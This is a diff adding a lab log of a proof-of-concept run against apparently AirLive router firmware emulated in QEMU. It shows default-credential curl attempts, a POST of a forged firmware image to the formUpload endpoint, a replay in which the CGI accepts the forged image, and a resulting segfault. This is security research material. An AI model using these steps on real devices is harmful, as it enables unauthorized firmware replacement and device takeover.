@@ -1,0 +1,46 @@
+$ python3 poc/fs_run.py poc/build.py poc/fs/start poc/fs/observe <bodies> <out>    # host port 46349 -> guest :80
+  qemu-system-mipsel \
+    -name B06-22-poc \
+    -no-user-config \
+    -M malta \
+    -cpu 24Kf \
+    -m 256 \
+    -accel tcg \
+    -no-reboot \
+    -display none \
+    -monitor none \
+    -kernel <kernels>/vmlinux-4.19.0-21-4kc-malta \
+    -initrd <lab>/_work/firmware.cpio.gz \
+    -append 'console=ttyS0,115200 rdinit=/lab/start rootfstype=ramfs panic=0 loglevel=7' \
+    -serial file:out/fs/console.log \
+    -serial file:out/fs/observer.log \
+    -nic user,model=pcnet,restrict=on,ipv6=off,net=192.168.0.0/24,host=192.168.0.2,hostfwd=tcp:127.0.0.1:46349-192.168.0.1:80 \
+    -pidfile <lab>/_work/vendor.pid
+$ # ready after 16.0 s (vendor BusyBox init -> rcS -> lighttpd -f /etc/lighttpd/lighttpd.conf); curl via hostfwd:
+$ curl -s -i  http://127.0.0.1:46349/
+HTTP/1.1 401 Unauthorized    <- 333 bytes in 0.25 s
+$ curl -s -i -u admin:admin  http://127.0.0.1:46349/
+HTTP/1.1 401 Unauthorized    <- 333 bytes in 0.19 s
+$ curl -s -i -u admin:airlive  http://127.0.0.1:46349/
+HTTP/1.1 401 Unauthorized    <- 333 bytes in 0.21 s
+$ curl -s -i --data-binary @forged.bin.body  http://127.0.0.1:46349/goform/formUpload
+HTTP/1.1 401 Unauthorized    <- 333 bytes in 1.91 s
+# guest ttyS1 (/lab/observe): runtime state of the web login
+  -rw-r--r--    1 root     root            1 Dec 28 23:44 /etc/lighttpd/conf.d/.lighttpdpwd
+  -rw-r--r--    1 root     root           12 Jan  1  1970 /ro/etc/lighttpd/conf.d/.lighttpdpwd
+  Device.System.Password.Name=admin
+  Device.System.Password.Password=airlive
+  /var/log/error.log: 2 x '(http_auth.c.877) get_password failed, IP: 192.168.0.2' (one per credentialed request)
+  2026-12-28 23:44:23: (http_auth.c.877) get_password failed, IP: 192.168.0.2 
+$ # guest ttyS1: /lab/replay -> the unmodified CGI, run as lighttpd's mod_cgi would (env + body on stdin)
+  --- tampered ---
+  -rwxr-xr-x    1 root     root      5398683 Jan  1  1970 /lab/tampered.bin.body
+  Content-type: text/html
+  document.location.replace("../uploadError.html?Status=33")[cgi parent exit=0]
+  --- forged ---
+  -rwxr-xr-x    1 root     root      5398683 Jan  1  1970 /lab/forged.bin.body
+  Content-type: text/html
+  document.location.replace("../upgrading.html")[cgi parent exit=0]
+  [   48.135649] do_page_fault(): sending SIGSEGV to fmupload.cgi for invalid read access from 00000048
+  [   48.135687] epc = 77e62f98 in libc.so.0[77e25000+5b000]
+  [   48.136082] ra  = 0040103c in fmupload.cgi[400000+4000]
